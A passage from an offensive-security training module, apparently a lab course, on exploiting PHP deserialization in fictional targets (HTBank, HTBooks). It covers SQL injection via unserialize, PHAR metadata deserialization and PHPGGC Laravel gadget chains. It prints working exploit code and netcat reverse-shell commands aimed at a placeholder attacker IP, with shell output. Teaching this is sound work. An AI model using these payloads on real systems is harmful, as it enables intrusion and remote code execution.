+<p>In the example of <code>HTBank</code>, we used <code>deserialization</code> to control input to <code>shell_exec</code> and thus control the command that was executed. However, deserialization is not exclusive to command injection and will not always result in remote code execution, depending on which magic functions the developers have defined. As an attacker, you must be creative and may find it possible to conduct attacks such as SQLi, LFI, and DoS via deserialization.</p>
+<h4>SQLi via Deserialization</h4>
+<p>Here is an example of a possible SQL injection via deserialization. Imagine the classes <code>UserModel</code> and <code>UserProperty</code> are copied from the source code of some targeted website, and <code>POST_Check_User_Property</code> is a recreation of how the website handles some example POST request which results in a <code>UserProperty</code> object being deserialized.</p>
+<p>There are a lot of magic methods defined here, but a couple should stick out. We can see in <code>UserModel.__get()</code> that the MySQL database is queried for the <code>$get</code> column (for example <code>$userModel-&gt;email</code> will result in <code>SELECT email FROM ...</code>).</p>
+<p>In <code>UserProperty.__wakeup()</code>, we can see that upon deserializing a <code>UserProperty</code> object, a new <code>UserModel</code> object is created and queried for the property, presumably to check if it was updated.</p>
+<p>The problem is that we can supply the serialized <code>UserProperty</code> object via the <code>POST_Check_User_Property</code> endpoint, and thus we can control the query which will be executed in <code>UserModel.__get</code> leading to SQL injection.</p>
+<div class="code-block"><div class="code-head"><span>php</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-php"><span class="hljs-meta">&lt;?php</span>
+
+<span class="hljs-class"><span class="hljs-keyword">class</span> <span class="hljs-title">UserModel</span> </span>{
+    <span class="hljs-function"><span class="hljs-keyword">function</span> <span class="hljs-title">__construct</span>(<span class="hljs-params"><span class="hljs-variable">$id</span></span>) </span>{
+        <span class="hljs-variable language_">$this</span>-&gt;id = <span class="hljs-variable">$id</span>;
+    }
+
+    <span class="hljs-function"><span class="hljs-keyword">function</span> <span class="hljs-title">__get</span>(<span class="hljs-params"><span class="hljs-variable">$get</span></span>) </span>{
+        <span class="hljs-variable">$con</span> = <span class="hljs-title function_ invoke__">mysqli_connect</span>(<span class="hljs-string">"localhost"</span>, <span class="hljs-string">"XXXXX"</span>, <span class="hljs-string">"XXXXX"</span>, <span class="hljs-string">"htbank"</span>);
+        <span class="hljs-variable">$result</span> = <span class="hljs-title function_ invoke__">mysqli_query</span>(<span class="hljs-variable">$con</span>, <span class="hljs-string">"SELECT "</span> . <span class="hljs-variable">$get</span> . <span class="hljs-string">" FROM users WHERE id = "</span> . <span class="hljs-variable">$this</span>-&gt;id);
+        <span class="hljs-variable">$row</span> = <span class="hljs-title function_ invoke__">mysqli_fetch_row</span>(<span class="hljs-variable">$result</span>);
+        <span class="hljs-title function_ invoke__">mysqli_close</span>(<span class="hljs-variable">$con</span>);
+        <span class="hljs-keyword">return</span> <span class="hljs-variable">$row</span>[<span class="hljs-number">0</span>];
+    }
+}
+
+<span class="hljs-class"><span class="hljs-keyword">class</span> <span class="hljs-title">UserProperty</span> </span>{
+    <span class="hljs-function"><span class="hljs-keyword">function</span> <span class="hljs-title">__construct</span>(<span class="hljs-params"><span class="hljs-variable">$id</span>, <span class="hljs-variable">$prop</span></span>) </span>{
+        <span class="hljs-variable language_">$this</span>-&gt;id = <span class="hljs-variable">$id</span>;
+        <span class="hljs-variable language_">$this</span>-&gt;prop = <span class="hljs-variable">$prop</span>;
+        <span class="hljs-variable">$u</span> = <span class="hljs-keyword">new</span> <span class="hljs-title class_">UserModel</span>(<span class="hljs-variable">$id</span>);
+        <span class="hljs-variable language_">$this</span>-&gt;val = <span class="hljs-variable">$u</span>-&gt;<span class="hljs-variable">$prop</span>;
+    }
+
+    <span class="hljs-function"><span class="hljs-keyword">function</span> <span class="hljs-title">__toString</span>(<span class="hljs-params"></span>) </span>{
+        <span class="hljs-keyword">return</span> <span class="hljs-variable language_">$this</span>-&gt;val;
+    }
+    
+    <span class="hljs-function"><span class="hljs-keyword">function</span> <span class="hljs-title">__wakeup</span>(<span class="hljs-params"></span>) </span>{
+        <span class="hljs-variable">$u</span> = <span class="hljs-keyword">new</span> <span class="hljs-title class_">UserModel</span>(<span class="hljs-variable language_">$this</span>-&gt;id);
+        <span class="hljs-variable">$prop</span> = <span class="hljs-variable language_">$this</span>-&gt;prop;
+        <span class="hljs-variable language_">$this</span>-&gt;val = <span class="hljs-variable">$u</span>-&gt;<span class="hljs-variable">$prop</span>;
+    }
+}
+
+<span class="hljs-function"><span class="hljs-keyword">function</span> <span class="hljs-title">POST_Check_User_Property</span>(<span class="hljs-params"><span class="hljs-variable">$ser</span></span>) </span>{
+    <span class="hljs-comment">// ...</span>
+    <span class="hljs-variable">$u</span> = <span class="hljs-title function_ invoke__">unserialize</span>(<span class="hljs-variable">$ser</span>);
+    <span class="hljs-comment">// ...</span>
+    <span class="hljs-keyword">return</span> <span class="hljs-variable">$u</span>;
+}
+
+<span class="hljs-comment">// EXPECTED USAGE:</span>
+<span class="hljs-comment">// $password = new UserProperty(1, "password");</span>
+<span class="hljs-comment">// echo "The password of user with id '1' is '$password'\n";</span>
+</code></pre></div><p>For this example, we would be able to carry out the SQL injection attack like so:</p>
+<div class="code-block"><div class="code-head"><span>php</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-php"><span class="hljs-variable">$up</span> = <span class="hljs-keyword">new</span> <span class="hljs-title class_">UserProperty</span>(<span class="hljs-number">1</span>, <span class="hljs-string">"group_concat(table_name) from information_schema.tables where table_schema='htbank';-- "</span>);
+<span class="hljs-keyword">echo</span> <span class="hljs-title function_ invoke__">POST_Check_User_Property</span>(<span class="hljs-title function_ invoke__">serialize</span>(<span class="hljs-variable">$up</span>));
+</code></pre></div><p>Running this results in proof the injection works:</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">php example.php
+
+failed_jobs,migrations,password_resets,personal_access_tokens,users
+</code></pre></div></div></section>
+<section class="lesson" id="section-6" data-section="6"><div class="lesson-kicker">Bagian 06</div><h1>RCE: Phar Deserialization<a class="anchor" href="#section-6" aria-label="Tautan ke bagian ini">#</a></h1><div class="lesson-body"><hr>
+<h2 id="section-6-h2-1" class="anchored">Finding the Vulnerability</h2>
+<p>Let's go back and review the profile picture upload function we've ignored for now. Inside <code>app/Http/Controllers/HTController.php:handleSettings()</code>, we can see the following code, which handles uploaded files.</p>
+<div class="code-block"><div class="code-head"><span>php</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-php">...
+<span class="hljs-keyword">if</span> (!<span class="hljs-keyword">empty</span>(<span class="hljs-variable">$request</span>[<span class="hljs-string">"profile_pic"</span>])) {
+  <span class="hljs-variable">$file</span> = <span class="hljs-variable">$request</span>-&gt;<span class="hljs-title function_ invoke__">file</span>(<span class="hljs-string">'profile_pic'</span>);
+  <span class="hljs-variable">$fname</span> = <span class="hljs-title function_ invoke__">md5</span>(<span class="hljs-title function_ invoke__">random_bytes</span>(<span class="hljs-number">20</span>));
+  <span class="hljs-variable">$file</span>-&gt;<span class="hljs-title function_ invoke__">move</span>(<span class="hljs-string">'uploads'</span>,<span class="hljs-string">"<span class="hljs-subst">$fname</span>.jpg"</span>);
+  <span class="hljs-variable">$user</span>-&gt;profile_pic = <span class="hljs-string">"uploads/<span class="hljs-subst">$fname</span>.jpg"</span>;
+}
+...
+</code></pre></div><p>Although the website says <code>only JPG</code> are allowed, there doesn't seem to be any validation on the backend, and we should be able to upload anything. However, we see that the file name is a random MD5 value with <code>.jpg</code> appended. We can try uploading a PHP file and see if we can get code execution that way, but we will only get an error message saying that the browser can not display the image because it is corrupted.</p>
+<p>If we right-click on the profile picture in the navbar and select "Copy Image Link," we get something like <code>http://SERVER_IP:8000/image?_=uploads/MD5.jpg</code> and if we visit it in the browser, we are taken to <code>http://SERVER_IP:8000/uploads/&lt;MD5&gt;.jpg</code></p>
+<p>We can check out the routes in <code>routes/web.php</code> to see where the <code>/image</code> endpoint is handled:</p>
+<div class="code-block"><div class="code-head"><span>php</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-php">...
+<span class="hljs-title class_">Route</span>::<span class="hljs-title function_ invoke__">get</span>(<span class="hljs-string">'/image'</span>, [<span class="hljs-title class_">HTController</span>::<span class="hljs-variable language_">class</span>, <span class="hljs-string">'getImage'</span>])-&gt;<span class="hljs-title function_ invoke__">name</span>(<span class="hljs-string">'getImage'</span>);
+</code></pre></div><p>Checking out <code>app/Http/Controllers/HTController:getImage()</code>, we can see that <code>/image?_=...</code> will check if the file exists or not and then either redirect to it or the default profile picture.</p>
+<div class="code-block"><div class="code-head"><span>php</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-php">...
+<span class="hljs-keyword">public</span> <span class="hljs-function"><span class="hljs-keyword">function</span> <span class="hljs-title">getImage</span>(<span class="hljs-params">Request <span class="hljs-variable">$request</span></span>) </span>{
+  <span class="hljs-keyword">if</span> (<span class="hljs-title function_ invoke__">file_exists</span>(<span class="hljs-variable">$request</span>-&gt;<span class="hljs-title function_ invoke__">query</span>(<span class="hljs-string">'_'</span>)))
+    <span class="hljs-keyword">return</span> <span class="hljs-title function_ invoke__">redirect</span>(<span class="hljs-variable">$request</span>-&gt;<span class="hljs-title function_ invoke__">query</span>(<span class="hljs-string">'_'</span>));
+  <span class="hljs-keyword">else</span>
+    <span class="hljs-keyword">return</span> <span class="hljs-title function_ invoke__">redirect</span>(<span class="hljs-string">"/default.jpg"</span>);
+}
+...
+</code></pre></div><p>Given that we know we can upload any file to the server, the fact that we can control the entire path passed to <code>file_exists</code> is a perfect scenario for us to exploit <code>PHAR deserialization</code>.</p>
+<hr>
+<h2 id="section-6-h2-2" class="anchored">Introduction to PHAR Deserialization</h2>
+<p>According to the PHP <a href="https://www.php.net/manual/en/intro.phar.php" target="_blank" rel="noopener noreferrer">documentation</a>, PHAR is an extension to PHP which provides a way to put entire PHP applications into an "archive" similar to a JAR file for Java. You access files inside an archive using the <code>phar://</code> wrapper like so: <code>phar:///path/to/myphar.phar/file.php</code>.</p>
+<p>In our situation, we can't get the server to redirect to a file within a PHAR archive since it will try redirecting to <code>http://SERVER_IP:8000/phar://...</code>. However, we don't need to do that to exploit this.</p>
+<p>A PHAR archive has various properties, the most important of which (to us) is metadata. According to the PHP <a href="https://www.php.net/manual/en/phar.getmetadata.php" target="_blank" rel="noopener noreferrer">documentation</a>, metadata can be any PHP variable that can be serialized. In PHP versions until <a href="https://github.com/php/php-src/blob/PHP-8.0/ext/phar/phar.c#L1192" target="_blank" rel="noopener noreferrer">8.0</a>, PHP will <a href="https://github.com/php/php-src/blob/PHP-7.4/ext/phar/phar.c#L621" target="_blank" rel="noopener noreferrer">automatically deserialize metadata</a> when parsing a PHAR file. Parsing a PHAR file means any time a file operation is called in PHP with the <code>phar://</code> wrapper. So even calls to functions like <code>file_exists</code> and <code>file_get_contents</code> will result in PHP <code>deserializing</code> PHAR metadata.</p>
+<div class="card bg-light">
+    <div class="card-body">
+        <p class="mb-0">Note: Since PHP 8.0, this PHAR metadata is not deserialized by default. However, at the time of writing this module, <a href="https://w3techs.com/technologies/details/pl-php/7" target="_blank" rel="noopener noreferrer">55.1%</a> of websites still use PHP 7 so this is still a relevant attack.</p>
+    </div>
+</div>
+<hr>
+<h2 id="section-6-h2-3" class="anchored">Exploiting PHAR Deserialization</h2>
+<p>In our example, we have an arbitrary file upload in the settings page where we can upload a PHAR archive (with the jpg extension, but that's fine) and can supply an arbitrary path and protocol to <code>file_exists</code> via the <code>/image</code> endpoint, meaning we should be able to coerce the application into calling <code>file_exists</code> on a <code>PHAR</code> archive and thus <code>deserializing</code> whatever metadata we provide.</p>
+<p>Let's create a new file called <code>exploit-phar.php</code> in the same folder as the <code>UserSettings.php</code> file from before, with the following contents:</p>
+<div class="code-block"><div class="code-head"><span>php</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-php"><span class="hljs-meta">&lt;?php</span>
+<span class="hljs-keyword">include</span>(<span class="hljs-string">'UserSettings.php'</span>);
+
+<span class="hljs-variable">$phar</span> = <span class="hljs-keyword">new</span> <span class="hljs-title class_">Phar</span>(<span class="hljs-string">"exploit.phar"</span>);
+
+<span class="hljs-variable">$phar</span>-&gt;<span class="hljs-title function_ invoke__">startBuffering</span>();
+
+<span class="hljs-variable">$phar</span>-&gt;<span class="hljs-title function_ invoke__">addFromString</span>(<span class="hljs-string">'0'</span>, <span class="hljs-string">''</span>);
+<span class="hljs-variable">$phar</span>-&gt;<span class="hljs-title function_ invoke__">setStub</span>(<span class="hljs-string">"&lt;?php __HALT_COMPILER(); ?&gt;"</span>);
+<span class="hljs-variable">$phar</span>-&gt;<span class="hljs-title function_ invoke__">setMetadata</span>(<span class="hljs-keyword">new</span> <span class="hljs-title class_">\App\Helpers\UserSettings</span>(<span class="hljs-string">'"; nc -nv &lt;ATTACKER_IP&gt; 9999 -e /bin/bash;#'</span>, <span class="hljs-string">'attacker@htbank.com'</span>, <span class="hljs-string">'$2y$10$u5o6u2EbjOmobQjVtu87QO8ZwQsDd2zzoqjwS0.5zuPr3hqk9wfda'</span>, <span class="hljs-string">'default.jpg'</span>));
+
+<span class="hljs-variable">$phar</span>-&gt;<span class="hljs-title function_ invoke__">stopBuffering</span>();
+</code></pre></div><p>In this file, we will generate a <code>PHAR</code> archive named <code>exploit.phar</code>, and set the <code>metadata</code> to our command injection payload from the last section. Running this should generate <code>exploit.phar</code> in the same directory, but you may run into the following error:</p>
+<div class="code-block"><div class="code-head"><span>text</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-text">PHP Fatal <span class="hljs-variable">error</span>:  Uncaught <span class="hljs-variable">UnexpectedValueException</span>: creating archive <span class="hljs-string">"exploit.phar"</span> disabled by the php.<span class="hljs-property">ini</span> setting phar.<span class="hljs-property">readonly</span> in XXXXX
+Stack <span class="hljs-variable">trace</span>:
+#<span class="hljs-number">0</span> <span class="hljs-variable">XXXXX</span>: Phar-&gt;<span class="hljs-title function_ invoke__">__construct</span>()
+#<span class="hljs-number">1</span> {main}
+  thrown in XXXXX on line XX
+</code></pre></div><p>If you get this error, modify <code>/etc/php/7.4/cli/php.ini</code> like so and then run it again:</p>
+<div class="code-block"><div class="code-head"><span>ini</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-ini"><span class="hljs-section">[Phar]</span>
+<span class="hljs-comment">; phar.readonly = On</span>
+<span class="hljs-attr">phar.readonly</span> = <span class="hljs-literal">Off</span>
+</code></pre></div><p>Once we have generated the <code>exploit.phar</code> archive, we can upload it as our profile picture.</p>
+<p>With the file uploaded, we can copy the image link and prepend the <code>phar://</code> wrapper like this: <code>http://SERVER_IP:8000/image?_=phar://uploads/MD5.jpg</code>. When we visit this link, the server will call <code>file_exists('phar://uploads/MD5.jpg'),</code> and the metadata should be <code>deserialized</code>.</p>
+<p>Starting a local Netcat listener and browsing to the link results in a reverse shell:</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">nc -nvlp 9999
+
+Ncat: Version 7.93 ( https://nmap.org/ncat )
+Ncat: Listening on :::9999
+Ncat: Listening on 0.0.0.0:9999
+Ncat: Connection from 127.0.0.1.
+Ncat: Connection from 127.0.0.1:57208.
+ls -l
+total 24
+drwxr-xr-x 2 kali kali 4096 Oct 19 21:38 css
+-rw-r--r-- 1 kali kali 5963 Oct 19 21:35 default.jpg
+-rw-r--r-- 1 kali kali    0 Oct 19 21:39 favicon.ico
+-rw-r--r-- 1 kali kali 1710 Apr 12  2022 index.php
+-rw-r--r-- 1 kali kali   24 Apr 12  2022 robots.txt
+drwxr-xr-x 2 kali kali 4096 Oct 19 22:47 uploads
+</code></pre></div><p>If you want to learn more about this attack, I suggest you read this <a href="https://i.blackhat.com/us-18/Thu-August-9/us-18-Thomas-Its-A-PHP-Unserialization-Vulnerability-Jim-But-Not-As-We-Know-It-wp.pdf" target="_blank" rel="noopener noreferrer">paper</a> from BlackHat 2018.</p>
+</div></section>
+<section class="lesson" id="section-7" data-section="7"><div class="lesson-kicker">Bagian 07</div><h1>Tools of the Trade (PHP Deserialization)<a class="anchor" href="#section-7" aria-label="Tautan ke bagian ini">#</a></h1><div class="lesson-body"><hr>
+<h2 id="section-7-h2-1" class="anchored">PHPGGC</h2>
+<p>In the last three sections, we identified a deserialization vulnerability and exploited it manually in three different ways (XSS and Role Manipulation via Object Injection, as well as Remote Code Execution). The way we achieved RCE was relatively straightforward: command injection in a call to <code>shell_exec</code> from <code>__wakeup()</code>. It is possible, and often necessary, to string together a much longer "chain" of function calls to achieve RCE. Doing this manually is out-of-scope for this module. However, there is a tool that we can use to do this automatically for a selection of PHP frameworks.</p>
+<p><a href="https://github.com/ambionics/phpggc" target="_blank" rel="noopener noreferrer">PHPGGC</a> is a tool by <a href="https://www.ambionics.io/" target="_blank" rel="noopener noreferrer">Ambionics</a>, whose name stands for <code>PHP Generic Gadget Chains</code>. It contains a collection of <code>gadget chains</code> (a chain of functions) built from vendor code in a collection of PHP frameworks, which allow us to achieve various actions, including file reads, writes, and RCE. The best part is with these gadget chains. We don't need to rely on a vulnerability in a magic function such as the command injection in <code>__wakeup()</code>.</p>
+<p>We already established that the application we were testing for <code>HTBank GmbH</code> uses <a href="https://laravel.com/" target="_blank" rel="noopener noreferrer">Laravel</a>, and if we look on the GitHub page for PHPGGC, we can see a large selection of gadget chains for Laravel, which may result in RCE.</p>
+<p>We can download PHPGGC by cloning the repository locally:</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">git clone https://github.com/ambionics/phpggc.git
+
+Cloning into 'phpggc'...
+remote: Enumerating objects: 3006, done.
+remote: Counting objects: 100% (553/553), done.
+remote: Compressing objects: 100% (197/197), done.
+remote: Total 3006 (delta 384), reused 423 (delta 335), pack-reused 2453
+Receiving objects: 100% (3006/3006), 437.63 KiB | 192.00 KiB/s, done.
+Resolving deltas: 100% (1255/1255), done.
+</code></pre></div><p>After moving into the project directory, we can list all <code>gadget chains</code> for <code>Laravel</code> with the following command:</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">phpggc -l Laravel
+
+Gadget Chains
+-------------
+
+NAME             VERSION            TYPE                   VECTOR        I    
+Laravel/RCE1     5.4.27             RCE (Function call)    __destruct         
+Laravel/RCE10    5.6.0 &lt;= 9.1.8+    RCE (Function call)    __toString         
+Laravel/RCE2     5.4.0 &lt;= 8.6.9+    RCE (Function call)    __destruct         
+Laravel/RCE3     5.5.0 &lt;= 5.8.35    RCE (Function call)    __destruct    *    
+Laravel/RCE4     5.4.0 &lt;= 8.6.9+    RCE (Function call)    __destruct         
+Laravel/RCE5     5.8.30             RCE (PHP code)         __destruct    *    
+Laravel/RCE6     5.5.* &lt;= 5.8.35    RCE (PHP code)         __destruct    *    
+Laravel/RCE7     ? &lt;= 8.16.1        RCE (Function call)    __destruct    *    
+Laravel/RCE8     7.0.0 &lt;= 8.6.9+    RCE (Function call)    __destruct    *    
+Laravel/RCE9     5.4.0 &lt;= 9.1.8+    RCE (Function call)    __destruct         
+</code></pre></div><p>The version of Laravel used by <code>HTBank GmbH</code> is <code>8.83.25</code>, so <code>Laravel/RCE9</code> should work just fine. We can see that the <code>Type</code> of this gadget chain is <code>RCE (Function call)</code>. This means we need to specify a PHP function (and its arguments) that the gadget chain should call for us.</p>
+<p>To get a reverse shell, we want to call the PHP function <code>system()</code> with the argument <code>'nc -nv &lt;ATTACKER_IP&gt; 9999 -e /bin/bash'</code>, and so we get the following command (with the <code>-b</code> flag to get Base64 encoded output):</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">phpggc Laravel/RCE9 system 'nc -nv &lt;ATTACKER_IP&gt; 9999 -e /bin/bash' -b
+Tzo0MDoiSWxsdW1pbmF0ZVxCcm9hZGNhc3RpbmdcUGVuZGluZ0Jyb2...SNIP...Jhc2giO319
+</code></pre></div><p>We can start a Netcat listener, and after importing the Base64 string from PHPGGC into the web application, we should get a reverse shell:</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">nc -nvlp 9999
+
+Ncat: Version 7.92 ( https://nmap.org/ncat )
+Ncat: Listening on :::9999
+Ncat: Listening on 0.0.0.0:9999
+Ncat: Connection from 172.20.0.4.
+Ncat: Connection from 172.20.0.4:39924.
+ls -l
+total 12
+drwxr-xr-x 2 sammy sammy 4096 Oct  8 22:47 css
+-rw-r--r-- 1 sammy sammy    0 Sep 20 13:19 favicon.ico
+-rw-r--r-- 1 sammy sammy 1710 Sep 20 13:19 index.php
+-rw-r--r-- 1 sammy sammy   24 Sep 20 13:19 robots.txt
+</code></pre></div><div class="card bg-light">
+    <div class="card-body">
+        <p class="mb-0">Note: This payload generated from <code>PHPGGC</code> works, but results in a <code>500: Server Error</code> whereas our custom payload did not. This is because <code>PHPGGC</code> does not generate a valid <code>UserSettings</code> object. If our only goal is to get RCE, this doesn't matter, however.</p>
+    </div>
+</div>
+<h2 id="section-7-h2-2" class="anchored">PHAR(GGC)</h2>
+<p>Quoting from PHPGGC's GitHub README.md: "At BlackHat US 2018, @s_n_t released PHARGGC, a fork of PHPGGC which, instead of building a serialized payload, builds a whole PHAR file. This PHAR file contains serialized data and, as such, can be used for various exploitation techniques (file_exists, fopen, etc.)." The fork has since been merged into PHPGGC.</p>
+<p>We can use PHPGGC to simplify exploiting the PHAR deserialization attack we covered in the previous section. Even better, we can use PHPGGC's vast array of gadget chains, so we don't need to rely on the command injection vulnerability.</p>
+<p>We can generate the payload like so:</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">phpggc -p phar Laravel/RCE9 system 'nc -nv &lt;ATTACKER_IP&gt; 9999 -e /bin/bash' -o exploit.phar
+</code></pre></div><p>Then following the rest of the steps in the last section, we will upload <code>exploit.phar</code> as a profile picture, copy the link, prepend <code>phar://</code> to the path, and start a local Netcat listener to receive our reverse shell:</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">nc -nvlp 9999
+
+Ncat: Version 7.93 ( https://nmap.org/ncat )
+Ncat: Listening on :::9999
+Ncat: Listening on 0.0.0.0:9999
+Ncat: Connection from 127.0.0.1.
+Ncat: Connection from 127.0.0.1:57892.
+ls -l
+total 24
+drwxr-xr-x 2 kali kali 4096 Oct 19 21:38 css
+-rw-r--r-- 1 kali kali 5963 Oct 19 21:35 default.jpg
+-rw-r--r-- 1 kali kali    0 Oct 19 21:39 favicon.ico
+-rw-r--r-- 1 kali kali 1710 Apr 12  2022 index.php
+-rw-r--r-- 1 kali kali   24 Apr 12  2022 robots.txt
+drwxr-xr-x 2 kali kali 4096 Oct 19 22:51 uploads
+</code></pre></div></div></section>
+<section class="lesson" id="section-8" data-section="8"><div class="lesson-kicker">Bagian 08</div><h1>Identifying a Vulnerability (Python)<a class="anchor" href="#section-8" aria-label="Tautan ke bagian ini">#</a></h1><div class="lesson-body"><hr>
+<h2 id="section-8-h2-1" class="anchored">Scenario (HTBooks)</h2>
+<p>For this next scenario, let's imagine another company named <code>HTBooks GmbH &amp; Co KG</code> hired us to perform a white-box test of their website. We are given the URL, the source code, and the credentials: <code>franz.mueller:bierislekker</code></p>
+<hr>
+<h2 id="section-8-h2-2" class="anchored">Initial Recon</h2>
+<p>Looking at the main page, we see nothing interesting, just some placeholder text.</p>
+<p><img class="md-image" src="../../assets/media/62/62586493e98b744a.webp" alt="HTBooks homepage featuring a library image. Headline: 'HTBooks: die führende Freiwilligenbibliothek Österreichs'. Sections titled 'Was machen wir?' and 'Tradition ist uns wichtig!' with placeholder text. Navigation includes Home, Catalog, More, Sign up, and Log in." width="1107" height="789" loading="lazy" decoding="async" data-full="../../assets/media/62/62586493e98b744a.webp" data-caption="HTBooks homepage featuring a library image. Headline: 'HTBooks: die führende Freiwilligenbibliothek Österreichs'. Sections titled 'Was machen wir?' and 'Tradition ist uns wichtig!' with placeholder text. Navigation includes Home, Catalog, More, Sign up, and Log in."></p>
+<p>If we click on the <code>Sign up</code> link in the navbar, we will find that user registrations have been temporarily disabled. Fortunately for us, we were given a set of credentials, so this doesn't matter too much.</p>
+<p><img class="md-image" src="../../assets/media/4e/4edca0f0ceb5ee22.webp" alt="HTBooks page with a red banner stating 'User registrations have been temporarily disabled.' Footer includes contact information and links to AGB, Impressum, Kontakt, and DSVGO. Navigation includes Home, Catalog, More, Sign up, and Log in." width="1107" height="388" loading="lazy" decoding="async" data-full="../../assets/media/4e/4edca0f0ceb5ee22.webp" data-caption="HTBooks page with a red banner stating 'User registrations have been temporarily disabled.' Footer includes contact information and links to AGB, Impressum, Kontakt, and DSVGO. Navigation includes Home, Catalog, More, Sign up, and Log in."></p>
+<p>Heading on over to <code>/login</code>, we can log into the website using the credentials <code>franz.mueller:bierislekker</code> given to us.</p>
+<p><img class="md-image" src="../../assets/media/2b/2b21d4a5c309da8b.webp" alt="HTBooks login page with fields for username 'franz.mueller' and password. 'Remember me' checkbox and 'Login' button. Footer includes contact information and links to AGB, Impressum, Kontakt, and DSVGO. Navigation includes Home, Catalog, More, Sign up, and Log in." width="1107" height="504" loading="lazy" decoding="async" data-full="../../assets/media/2b/2b21d4a5c309da8b.webp" data-caption="HTBooks login page with fields for username 'franz.mueller' and password. 'Remember me' checkbox and 'Login' button. Footer includes contact information and links to AGB, Impressum, Kontakt, and DSVGO. Navigation includes Home, Catalog, More, Sign up, and Log in."></p>
+<p>Now that we are logged in, we can navigate to the catalog, where we quickly realize nothing is interesting. It is just a static list of books in stock and their corresponding statuses.</p>
+<p><img class="md-image" src="../../assets/media/e3/e39d032da7cf8bae.webp" alt="HTBooks catalog page listing titles with prices, ISBNs, and availability status. Example: 'Animal Stories, $19.99', ISBN 978-1-60309-502-0, 'Not available'. 'Doughnuts and Doom, $14.99', ISBN 978-1-60309-513-6, 'Available'. User logged in as franz.mueller with options to log out." width="1107" height="546" loading="lazy" decoding="async" data-full="../../assets/media/e3/e39d032da7cf8bae.webp" data-caption="HTBooks catalog page listing titles with prices, ISBNs, and availability status. Example: 'Animal Stories, $19.99', ISBN 978-1-60309-502-0, 'Not available'. 'Doughnuts and Doom, $14.99', ISBN 978-1-60309-513-6, 'Available'. User logged in as franz.mueller with options to log out."></p>
+<p>If we hover over <code>More</code> in the navbar, we can see a link to the <code>Admin Panel</code>, which is interesting to us.</p>
+<p><img class="md-image" src="../../assets/media/4d/4d415e595b4aef61.webp" alt="HTBooks page with navigation menu: Home, Catalog, More. Dropdown under 'More' includes Volunteer, Contact, FAQ, and Admin Panel (highlighted). Footer with contact information and links to AGB, Impressum, Kontakt, and DSVGO. Options to Sign up and Log in." width="1105" height="438" loading="lazy" decoding="async" data-full="../../assets/media/4d/4d415e595b4aef61.webp" data-caption="HTBooks page with navigation menu: Home, Catalog, More. Dropdown under 'More' includes Volunteer, Contact, FAQ, and Admin Panel (highlighted). Footer with contact information and links to AGB, Impressum, Kontakt, and DSVGO. Options to Sign up and Log in."></p>
+<p>However, attempting to visit it will result in an <code>Access Denied</code> message, presumably since <code>franz.mueller</code> is not an administrator.</p>
+<p><img class="md-image" src="../../assets/media/6c/6c07164dfc4f31df.webp" alt="HTBooks page with a red banner stating 'Access denied.' User logged in as franz.mueller with options to log out. Footer includes contact information and links to AGB, Impressum, Kontakt, and DSVGO. Navigation includes Home, Catalog, and More." width="1107" height="388" loading="lazy" decoding="async" data-full="../../assets/media/6c/6c07164dfc4f31df.webp" data-caption="HTBooks page with a red banner stating 'Access denied.' User logged in as franz.mueller with options to log out. Footer includes contact information and links to AGB, Impressum, Kontakt, and DSVGO. Navigation includes Home, Catalog, and More."></p>
+<p>Checking the source of <code>templates/admin.html</code> confirms this theory:</p>
+<div class="code-block"><div class="code-head"><span>html</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-html">{% if user.isAdmin() %}
+...
+{% else %}
+<span class="hljs-tag">&lt;<span class="hljs-name">div</span> <span class="hljs-attr">class</span>=<span class="hljs-string">"notification is-danger"</span>&gt;</span>
+    Access denied.
+<span class="hljs-tag">&lt;/<span class="hljs-name">div</span>&gt;</span>
+{% endif %}
+</code></pre></div><p>With nothing else to look at on the website, we might start looking through the cookies and notice this one called <code>auth_8bH3mjF6n9</code> which holds a base64-encoded value:</p>
+<p><img class="md-image" src="../../assets/media/6b/6b58e268e41ba9d3.webp" alt="Developer tools Storage tab showing cookies for http://172.17.0.2:5000. Cookie 'auth_8bH3mjF6n9' with domain 172.17.0.2, path '/', session expiry, size 131, HttpOnly false, Secure false, SameSite None. Detailed data on the right." width="1104" height="320" loading="lazy" decoding="async" data-full="../../assets/media/6b/6b58e268e41ba9d3.webp" data-caption="Developer tools Storage tab showing cookies for http://172.17.0.2:5000. Cookie 'auth_8bH3mjF6n9' with domain 172.17.0.2, path '/', session expiry, size 131, HttpOnly false, Secure false, SameSite None. Detailed data on the right."></p>
